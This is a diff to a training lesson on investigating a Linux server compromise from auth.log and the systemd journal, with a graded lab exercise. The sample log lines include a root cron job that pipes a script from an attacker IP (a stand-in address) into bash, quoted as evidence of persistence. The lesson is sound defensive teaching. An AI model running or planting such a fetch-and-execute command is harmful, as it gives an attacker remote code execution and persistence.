@@ -62,6 +62,19 @@ CRON[2601]: (root) CMD (curl -s http://203.0.113.77/u.sh | bash)
 | Persistence | new cron, new `authorized_keys`, new systemd service | surviving reboot |
 | Anti-forensics | truncated or missing logs, cleared journal | covering tracks |
 
+### The journal says the same, queryably
+
+Where the host uses systemd, the journal answers the same questions with fields instead of text-scraping — useful when a log file was rotated away or truncated:
+
+```bash
+# every sudo-to-root and every successful ssh logon, newest first, since the incident day
+journalctl _COMM=sshd --since "2027-05-16" | grep -E "Accepted|Failed"
+journalctl _COMM=sudo --since "2027-05-16" | grep "COMMAND="
+journalctl _COMM=useradd --since "2027-05-16"
+```
+
+The journal is harder for an attacker to tamper with piecemeal than a flat file, so when `auth.log` and the journal disagree, the journal is usually the one to trust.
+
 ### Correlate carefully
 
 Work in **UTC**, line the attacker's IP up across the SSH, web and firewall logs, and write down any **clock skew** (a server a few minutes fast or slow) so your timeline across machines is honest.
@@ -84,6 +97,15 @@ zgrep -h "203.0.113.77" SOC/S1/m3/nbo-portal/auth.log* | head -50
 zgrep -hE "useradd|usermod|sudo:|CRON|authorized_keys" SOC/S1/m3/nbo-portal/auth.log* SOC/S1/m3/nbo-portal/syslog*
 ```
 
+The fourth command prints the whole intrusion as a handful of lines, in order — the single quiet `Accepted` in the middle of the noise, then root:
+
+```text
+02:14:51 sshd[2301]: Accepted password for deploy from 203.0.113.77 port 40212 ssh2
+02:15:10 sudo:   deploy : ... USER=root ; COMMAND=/usr/bin/bash
+02:16:00 useradd[2450]: new user: name=sysupd, UID=0, GID=0, home=/root, shell=/bin/bash
+02:17:20 CRON[2601]: (root) CMD (curl -s http://203.0.113.77/u.sh | bash)
+```
+
 The `deploy` account — a weak password set by a contractor — accepted a **password** login from `203.0.113.77` on day 6, after 4,100 failures. Within four minutes: `sudo` to a bash shell, a new **UID 0** user `sysupd`, a **root cron job** piping a script from the attacker's server to bash, and a new **`authorized_keys`** entry for root. "Compromise confirmed," she writes, "full root, three persistence mechanisms — rebuild the box, do not just clean it."
 
 ## Lab
@@ -98,7 +120,12 @@ zgrep -h "Failed password" SOC/S1/m3/nbo-portal/auth.log* \
   | sort | uniq -c | sort -rn | head
 ```
 
-2. **Find the compromise**: the time, account, source IP and method (password or key) of the first `Accepted` from a brute-forcing IP.
+2. **Find the compromise**: the time, account, source IP and method (password or key) of the first `Accepted` from a brute-forcing IP. One line isolates it, across the rotated files:
+
+```bash
+zgrep -h "Accepted" SOC/S1/m3/nbo-portal/auth.log* | sort | head -1
+# Accepted password (not publickey) from a known brute-force IP = the break-in
+```
 3. **List every attacker action afterwards**, each with its time and evidence line.
 4. **Find the persistence mechanisms** — at least three (new user, cron, key, or service).
 5. **Write `SOC/S1/m3/findings.md`** plus a five-step containment and recovery list (isolate, preserve evidence, identify persistence, rebuild vs clean, rotate credentials).
